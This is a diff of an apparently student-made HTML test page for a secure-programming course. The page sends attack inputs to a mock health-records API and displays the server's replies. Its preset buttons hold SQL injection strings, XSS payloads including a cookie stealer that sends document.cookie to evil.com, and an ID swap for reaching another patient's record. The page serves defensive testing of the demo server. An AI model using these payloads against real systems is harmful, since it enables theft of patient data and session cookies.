@@ -1,42 +1,492 @@
 <!DOCTYPE html>
-<html>
-<head><title>HealthTech Global EHR (Vulnerable Demo)</title></head>
-<body style="font-family: Arial, sans-serif; max-width: 700px; margin: 30px auto;">
-  <h1>HealthTech Global Portal (Logged in as Patient ID: 1002)</h1>
-  
-  <h3>1. View Patient Profile (Flaw 1: BOLA/IDOR Test)</h3>
-  <a href="/api/v1/patients/1002/profile" target="_blank">My Profile (1002)</a> | 
-  <a href="/api/v1/patients/1003/profile" target="_blank">Victim Profile (1003)</a>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>HealthTech Global | Patient Portal (Secure Build)</title>
+  <style>
+    /* ---------- Design tokens ---------- */
+    :root {
+      --paper:   #F1F6F5;  /* chart paper background */
+      --surface: #FFFFFF;  /* panels */
+      --ink:     #17323A;  /* main text */
+      --muted:   #56707A;  /* secondary text */
+      --line:    #C8D7D4;  /* borders */
+      --ward:    #0F6E6A;  /* primary teal */
+      --ward-dk: #0A4F4C;
+      --monitor: #062A2E;  /* response monitor screen */
+      --ok:      #5BE3A0;  /* 2xx */
+      --warn:    #F2B33D;  /* 4xx */
+      --err:     #FF6B5E;  /* 5xx */
+      --head: "Bahnschrift", "DIN Alternate", "Arial Narrow", "Segoe UI", sans-serif;
+      --body: "Segoe UI", system-ui, -apple-system, Roboto, Arial, sans-serif;
+      --mono: "Cascadia Mono", Consolas, "SF Mono", Menlo, monospace;
+    }
 
-  <h3>2. Clinical Search (Flaw 2: SQLi & Flaw 5A: Stack Leak Test)</h3>
-  <form action="/api/v1/clinical/search" method="GET" target="_blank">
-    <input name="q" placeholder="Try: ' OR '1'='1  or  ERROR" size="35">
-    <button type="submit">Search</button>
-  </form>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      background: var(--paper);
+      color: var(--ink);
+      font: 16px/1.55 var(--body);
+    }
+    h1, h2, h3 { font-family: var(--head); font-weight: 600; margin: 0; letter-spacing: 0.01em; }
+    a { color: var(--ward); }
+    :focus-visible { outline: 3px solid var(--warn); outline-offset: 2px; }
 
-  <h3>3. Add Prescription Note (Flaw 3: Stored XSS Test)</h3>
-  <form id="xssForm">
-    <input id="noteInput" placeholder="Try: <script>alert('XSS')</script>" size="40">
-    <button type="submit">Save Note</button>
-  </form>
-  <p><a href="/api/v1/prescriptions/view" target="_blank">View Rendered Prescriptions</a></p>
+    /* ---------- Top bar ---------- */
+    .topbar {
+      background: var(--ward-dk);
+      color: #fff;
+      padding: 14px 28px;
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      flex-wrap: wrap;
+    }
+    .brand { display: flex; align-items: center; gap: 12px; }
+    .brand-mark {
+      width: 34px; height: 34px; border-radius: 8px;
+      background: #fff; position: relative; flex: none;
+    }
+    /* medical cross drawn with CSS */
+    .brand-mark::before, .brand-mark::after {
+      content: ""; position: absolute; background: var(--ward);
+      left: 50%; top: 50%; transform: translate(-50%, -50%);
+    }
+    .brand-mark::before { width: 18px; height: 6px; }
+    .brand-mark::after  { width: 6px;  height: 18px; }
+    .brand h1 { font-size: 1.3rem; }
+    .brand span { display: block; font-size: 0.85rem; color: #BFE3DF; }
+    .build-badge {
+      border: 1px solid #7FD1C6;
+      color: #DFF7F3;
+      padding: 4px 12px;
+      border-radius: 999px;
+      font-size: 0.85rem;
+    }
 
-  <h3>4. Upload Lab Report (Flaw 4: Unrestricted File Upload Test)</h3>
-  <form action="/api/v1/lab-reports/upload" method="POST" enctype="multipart/form-data" target="_blank">
-    <input type="file" name="report">
-    <button type="submit">Upload</button>
-  </form>
+    /* ---------- Patient chart strip ---------- */
+    .chart-strip {
+      background: var(--surface);
+      border-bottom: 1px solid var(--line);
+      padding: 14px 28px;
+      display: flex;
+      flex-wrap: wrap;
+      gap: 10px 40px;
+    }
+    .chart-strip dt { font-size: 0.8rem; color: var(--muted); }
+    .chart-strip dd { margin: 0; font-weight: 600; }
+
+    /* ---------- Main layout ---------- */
+    .layout {
+      max-width: 1240px;
+      margin: 0 auto;
+      padding: 28px;
+      display: grid;
+      grid-template-columns: minmax(0, 7fr) minmax(0, 5fr);
+      gap: 28px;
+      align-items: start;
+    }
+    .tests { display: grid; gap: 20px; }
+
+    /* ---------- Test panels ---------- */
+    .panel {
+      background: var(--surface);
+      border: 1px solid var(--line);
+      border-left: 5px solid var(--ward);
+      border-radius: 6px;
+      padding: 20px 22px;
+    }
+    .panel-head { display: flex; justify-content: space-between; align-items: baseline; gap: 12px; flex-wrap: wrap; }
+    .panel h2 { font-size: 1.2rem; }
+    .flaw-tag {
+      font-size: 0.8rem;
+      color: var(--ward-dk);
+      background: #DDEFEC;
+      padding: 2px 10px;
+      border-radius: 4px;
+      white-space: nowrap;
+    }
+    .panel p.desc { margin: 6px 0 14px; color: var(--muted); max-width: 60ch; }
+
+    label { display: block; font-size: 0.9rem; font-weight: 600; margin-bottom: 6px; }
+    .row { display: flex; gap: 10px; flex-wrap: wrap; }
+    input[type="text"], textarea {
+      flex: 1 1 240px;
+      font: 15px var(--body);
+      color: var(--ink);
+      padding: 9px 12px;
+      border: 1px solid var(--line);
+      border-radius: 4px;
+      background: #FAFCFC;
+    }
+    textarea { width: 100%; min-height: 72px; resize: vertical; }
+    input[type="file"] { flex: 1 1 240px; font: 14px var(--body); }
+
+    button {
+      font: 600 15px var(--body);
+      cursor: pointer;
+      border-radius: 4px;
+      padding: 9px 18px;
+      border: 1px solid var(--ward);
+      background: var(--ward);
+      color: #fff;
+    }
+    button:hover { background: var(--ward-dk); }
+    button.secondary { background: #fff; color: var(--ward); }
+    button.secondary:hover { background: #EAF4F2; }
+
+    /* Payload shortcut buttons */
+    .tries { margin-top: 12px; display: flex; flex-wrap: wrap; gap: 8px; align-items: center; }
+    .tries span { font-size: 0.85rem; color: var(--muted); }
+    .try {
+      font: 13px var(--mono);
+      padding: 4px 10px;
+      background: #F6F9F9;
+      color: var(--ink);
+      border: 1px dashed var(--line);
+    }
+    .try:hover { background: #EAF4F2; }
+    .try.attack { border-color: #E3A9A2; color: #8A2E25; background: #FFF6F4; }
+    .try.attack:hover { background: #FFEAE6; }
+    .panel .extra { margin-top: 12px; font-size: 0.92rem; }
+
+    /* ---------- Response monitor (the standout element) ---------- */
+    .monitor {
+      position: sticky;
+      top: 20px;
+      background: var(--monitor);
+      color: #CFE9E6;
+      border-radius: 14px;
+      padding: 20px;
+      border: 6px solid #0C3D42;
+    }
+    .monitor h2 { font-size: 1rem; color: #8FC7C1; font-weight: 500; }
+    .request-line {
+      font: 14px var(--mono);
+      color: #E6F5F3;
+      margin: 10px 0 4px;
+      word-break: break-all;
+    }
+    .readout { display: flex; align-items: center; gap: 16px; margin: 8px 0 14px; }
+    .status-code {
+      font: 600 4.2rem/1 var(--head);
+      color: #3E6A6E;
+      min-width: 3ch;
+    }
+    .status-text { font-size: 1rem; color: #E6F5F3; }
+    .status-text small { display: block; color: #8FC7C1; font-size: 0.85rem; }
+    .monitor.ok   .status-code { color: var(--ok); }
+    .monitor.warn .status-code { color: var(--warn); }
+    .monitor.err  .status-code { color: var(--err); }
+
+    /* the one animation: a monitor "blip" when a new response arrives */
+    .trace { height: 34px; width: 100%; display: block; margin-bottom: 10px; }
+    .trace path { fill: none; stroke: #2B5A5E; stroke-width: 2; }
+    .monitor.ok   .trace path { stroke: var(--ok); }
+    .monitor.warn .trace path { stroke: var(--warn); }
+    .monitor.err  .trace path { stroke: var(--err); }
+    .trace.sweep path { stroke-dasharray: 400; animation: sweep 0.7s ease-out; }
+    @keyframes sweep { from { stroke-dashoffset: 400; } to { stroke-dashoffset: 0; } }
+    @media (prefers-reduced-motion: reduce) { .trace.sweep path { animation: none; } }
+
+    .body-box {
+      font: 13px/1.5 var(--mono);
+      background: #04211F;
+      border: 1px solid #0E4448;
+      border-radius: 6px;
+      padding: 12px;
+      max-height: 280px;
+      overflow: auto;
+      white-space: pre-wrap;
+      word-break: break-word;
+      margin: 0;
+      color: #CFE9E6;
+    }
+    .history { margin-top: 16px; }
+    .history h3 { font-size: 0.9rem; color: #8FC7C1; font-weight: 500; margin-bottom: 6px; }
+    .history ol { list-style: none; margin: 0; padding: 0; font: 13px var(--mono); }
+    .history li {
+      display: flex; gap: 10px;
+      padding: 5px 0;
+      border-top: 1px solid #0E4448;
+    }
+    .history .code { width: 3ch; font-weight: 700; }
+    .history .code.ok   { color: var(--ok); }
+    .history .code.warn { color: var(--warn); }
+    .history .code.err  { color: var(--err); }
+    .history .path { color: #CFE9E6; overflow: hidden; text-overflow: ellipsis; white-space: nowrap; }
+    .history .empty { color: #6E9C98; font-family: var(--body); }
+
+    footer {
+      max-width: 1240px; margin: 0 auto; padding: 8px 28px 32px;
+      color: var(--muted); font-size: 0.85rem;
+    }
+
+    /* ---------- Mobile ---------- */
+    @media (max-width: 900px) {
+      .layout { grid-template-columns: 1fr; padding: 18px; }
+      .monitor { position: static; }
+      .topbar, .chart-strip { padding-left: 18px; padding-right: 18px; }
+    }
+  </style>
+</head>
+<body>
+
+  <header class="topbar">
+    <div class="brand">
+      <div class="brand-mark" aria-hidden="true"></div>
+      <div>
+        <h1>HealthTech Global</h1>
+        <span>Patient portal</span>
+      </div>
+    </div>
+    <div class="build-badge">Secure build</div>
+  </header>
+
+  <!-- Patient chart strip: who is "logged in" (mock session in server.js) -->
+  <dl class="chart-strip">
+    <div><dt>Signed in as</dt><dd>Ahmad Zulkifli</dd></div>
+    <div><dt>Patient ID</dt><dd>1002</dd></div>
+    <div><dt>Role</dt><dd>Patient</dd></div>
+    <div><dt>Session cookie</dt><dd>HttpOnly, SameSite=Strict</dd></div>
+  </dl>
+
+  <main class="layout">
+    <section class="tests" aria-label="Security tests">
+
+      <!-- ===== Flaw 1: BOLA / IDOR ===== -->
+      <article class="panel">
+        <div class="panel-head">
+          <h2>View a patient profile</h2>
+          <span class="flaw-tag">Flaw 1: Access control</span>
+        </div>
+        <p class="desc">You are patient 1002. Opening another patient's record should be refused.</p>
+        <form id="profileForm">
+          <label for="patientId">Patient ID</label>
+          <div class="row">
+            <input type="text" id="patientId" value="1002" autocomplete="off">
+            <button type="submit">Open profile</button>
+          </div>
+        </form>
+        <div class="tries">
+          <span>Try:</span>
+          <button type="button" class="try" data-fill="patientId" data-value="1002" data-submit="profileForm">My record (1002)</button>
+          <button type="button" class="try attack" data-fill="patientId" data-value="1003" data-submit="profileForm">Another patient (1003)</button>
+        </div>
+      </article>
+
+      <!-- ===== Flaw 2: SQL Injection (+ 5A stack trace) ===== -->
+      <article class="panel">
+        <div class="panel-head">
+          <h2>Search clinical notes</h2>
+          <span class="flaw-tag">Flaw 2: SQL injection</span>
+        </div>
+        <p class="desc">Searches only your own notes. SQL characters should be rejected before they reach the database.</p>
+        <form id="searchForm">
+          <label for="searchInput">Condition</label>
+          <div class="row">
+            <input type="text" id="searchInput" placeholder="e.g. Asthma" autocomplete="off">
+            <button type="submit">Search</button>
+          </div>
+        </form>
+        <div class="tries">
+          <span>Try:</span>
+          <button type="button" class="try" data-fill="searchInput" data-value="Asthma" data-submit="searchForm">Asthma</button>
+          <button type="button" class="try attack" data-fill="searchInput" data-value="' OR '1'='1" data-submit="searchForm">' OR '1'='1</button>
+          <button type="button" class="try attack" data-fill="searchInput" data-value="x' UNION SELECT 1,2--" data-submit="searchForm">UNION SELECT</button>
+          <button type="button" class="try attack" data-fill="searchInput" data-value="ERROR" data-submit="searchForm">ERROR (Flaw 5A)</button>
+        </div>
+      </article>
+
+      <!-- ===== Flaw 3: Stored XSS ===== -->
+      <article class="panel">
+        <div class="panel-head">
+          <h2>Add a prescription note</h2>
+          <span class="flaw-tag">Flaw 3: Stored XSS</span>
+        </div>
+        <p class="desc">Notes are checked on input and encoded on output, so scripts are never stored or run.</p>
+        <form id="noteForm">
+          <label for="noteInput">Note</label>
+          <textarea id="noteInput" placeholder="e.g. Take Amoxicillin 250mg (3x/day) for 7 days."></textarea>
+          <div class="row" style="margin-top:10px">
+            <button type="submit">Save note</button>
+          </div>
+        </form>
+        <div class="tries">
+          <span>Try:</span>
+          <button type="button" class="try" data-fill="noteInput" data-value="Take Panadol 500mg after meals." data-submit="noteForm">Normal note</button>
+          <button type="button" class="try attack" data-fill="noteInput" data-value="<script>alert('XSS')</script>" data-submit="noteForm">&lt;script&gt;</button>
+          <button type="button" class="try attack" data-fill="noteInput" data-value="<script>fetch('//evil.com?c='+document.cookie)</script>" data-submit="noteForm">Cookie stealer</button>
+          <button type="button" class="try attack" data-fill="noteInput" data-value="<img src=x onerror=alert(1)>" data-submit="noteForm">&lt;img onerror&gt;</button>
+        </div>
+        <p class="extra"><a href="/api/v1/prescriptions/view" target="_blank" rel="noopener">Open the prescription list</a> to check how saved notes are displayed.</p>
+      </article>
+
+      <!-- ===== Flaw 4: File upload ===== -->
+      <article class="panel">
+        <div class="panel-head">
+          <h2>Upload a lab report</h2>
+          <span class="flaw-tag">Flaw 4: File upload</span>
+        </div>
+        <p class="desc">Upload a lab report file and see how the server handles it.</p>
+        <form id="uploadForm">
+          <label for="reportFile">Report file</label>
+          <div class="row">
+            <input type="file" id="reportFile" name="report" required>
+            <button type="submit">Upload report</button>
+          </div>
+        </form>
+      </article>
+    </section>
+
+    <!-- ===== Server response monitor ===== -->
+    <aside class="monitor" id="monitor" aria-live="polite">
+      <h2>Server response</h2>
+      <svg class="trace" id="trace" viewBox="0 0 400 34" preserveAspectRatio="none" aria-hidden="true">
+        <path d="M0 17 H150 L162 17 L170 4 L180 30 L188 10 L196 17 H400"></path>
+      </svg>
+      <p class="request-line" id="requestLine">No request sent yet</p>
+      <div class="readout">
+        <div class="status-code" id="statusCode">---</div>
+        <div class="status-text" id="statusText">Waiting<small>Run a test on the left to see the reply here.</small></div>
+      </div>
+      <pre class="body-box" id="bodyBox">{ }</pre>
+
+      <div class="history">
+        <h3>Recent requests</h3>
+        <ol id="historyList"><li class="empty">Nothing yet</li></ol>
+      </div>
+    </aside>
+  </main>
+
+  <footer>
+    TTTN3133 Secure Programming, Group KawanKawanSoman. Case Study 1: HealthTech Global. Demo data only.
+  </footer>
 
   <script>
-    document.getElementById('xssForm').onsubmit = async (e) => {
+    // NOTE: every server value is written with textContent (never innerHTML),
+    // so this page cannot be used to run injected HTML/JavaScript itself.
+
+    const monitor     = document.getElementById('monitor');
+    const trace       = document.getElementById('trace');
+    const requestLine = document.getElementById('requestLine');
+    const statusCode  = document.getElementById('statusCode');
+    const statusText  = document.getElementById('statusText');
+    const bodyBox     = document.getElementById('bodyBox');
+    const historyList = document.getElementById('historyList');
+    const history = [];
+
+    // Plain-language meaning of each status code for the demo audience
+    function explain(code) {
+      if (code >= 200 && code < 300) return ['Allowed', 'The server accepted the request.'];
+      if (code === 400) return ['Rejected', 'Input failed validation and was blocked.'];
+      if (code === 403) return ['Access denied', 'You are not allowed to see this record.'];
+      if (code === 404) return ['Not found', 'No record matches that ID.'];
+      if (code >= 500) return ['Server error', 'The server failed while handling the request.'];
+      return ['Response', ''];
+    }
+
+    function levelOf(code) {
+      if (code >= 200 && code < 300) return 'ok';
+      if (code >= 500 || code === 0) return 'err';
+      return 'warn';
+    }
+
+    // Show one response on the monitor
+    function showResponse(method, url, code, bodyText) {
+      const level = levelOf(code);
+      const [title, detail] = code === 0 ? ['No reply', 'Could not reach the server. Is it running?'] : explain(code);
+
+      monitor.classList.remove('ok', 'warn', 'err');
+      monitor.classList.add(level);
+
+      requestLine.textContent = method + ' ' + url;
+      statusCode.textContent  = code === 0 ? '---' : String(code);
+
+      statusText.textContent = title;
+      const small = document.createElement('small');
+      small.textContent = detail;
+      statusText.appendChild(small);
+
+      // Pretty-print JSON if possible, otherwise show raw text
+      try { bodyBox.textContent = JSON.stringify(JSON.parse(bodyText), null, 2); }
+      catch { bodyBox.textContent = bodyText || '(empty body)'; }
+
+      // replay the monitor blip
+      trace.classList.remove('sweep');
+      void trace.getBoundingClientRect();
+      trace.classList.add('sweep');
+
+      // keep the last 6 requests
+      history.unshift({ code, level, label: method + ' ' + url });
+      history.length = Math.min(history.length, 6);
+      historyList.replaceChildren(...history.map(h => {
+        const li = document.createElement('li');
+        const c = document.createElement('span');
+        c.className = 'code ' + h.level;
+        c.textContent = h.code === 0 ? '---' : h.code;
+        const p = document.createElement('span');
+        p.className = 'path';
+        p.textContent = h.label;
+        p.title = h.label;
+        li.append(c, p);
+        return li;
+      }));
+    }
+
+    // Send a request and show the result
+    async function send(method, url, options = {}) {
+      try {
+        const res = await fetch(url, { method, ...options });
+        const text = await res.text();
+        showResponse(method, url, res.status, text);
+      } catch (err) {
+        showResponse(method, url, 0, String(err));
+      }
+    }
+
+    // Flaw 1: profile
+    document.getElementById('profileForm').addEventListener('submit', e => {
       e.preventDefault();
-      await fetch('/api/v1/prescriptions/notes', {
-        method: 'POST',
+      const id = document.getElementById('patientId').value.trim();
+      send('GET', '/api/v1/patients/' + encodeURIComponent(id) + '/profile');
+    });
+
+    // Flaw 2: search
+    document.getElementById('searchForm').addEventListener('submit', e => {
+      e.preventDefault();
+      const q = document.getElementById('searchInput').value;
+      send('GET', '/api/v1/clinical/search?' + new URLSearchParams({ q }));
+    });
+
+    // Flaw 3: prescription note
+    document.getElementById('noteForm').addEventListener('submit', e => {
+      e.preventDefault();
+      send('POST', '/api/v1/prescriptions/notes', {
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({ note: document.getElementById('noteInput').value })
       });
-      alert('Saved! Click "View Rendered Prescriptions" to trigger XSS.');
-    };
+    });
+
+    // Flaw 4: upload
+    document.getElementById('uploadForm').addEventListener('submit', e => {
+      e.preventDefault();
+      const file = document.getElementById('reportFile').files[0];
+      const data = new FormData();
+      data.append('report', file);
+      send('POST', '/api/v1/lab-reports/upload', { body: data });
+    });
+
+    // "Try" buttons: fill the input with the payload, then submit that form
+    document.querySelectorAll('.try').forEach(btn => {
+      btn.addEventListener('click', () => {
+        document.getElementById(btn.dataset.fill).value = btn.dataset.value;
+        document.getElementById(btn.dataset.submit).requestSubmit();
+      });
+    });
   </script>
 </body>
 </html>
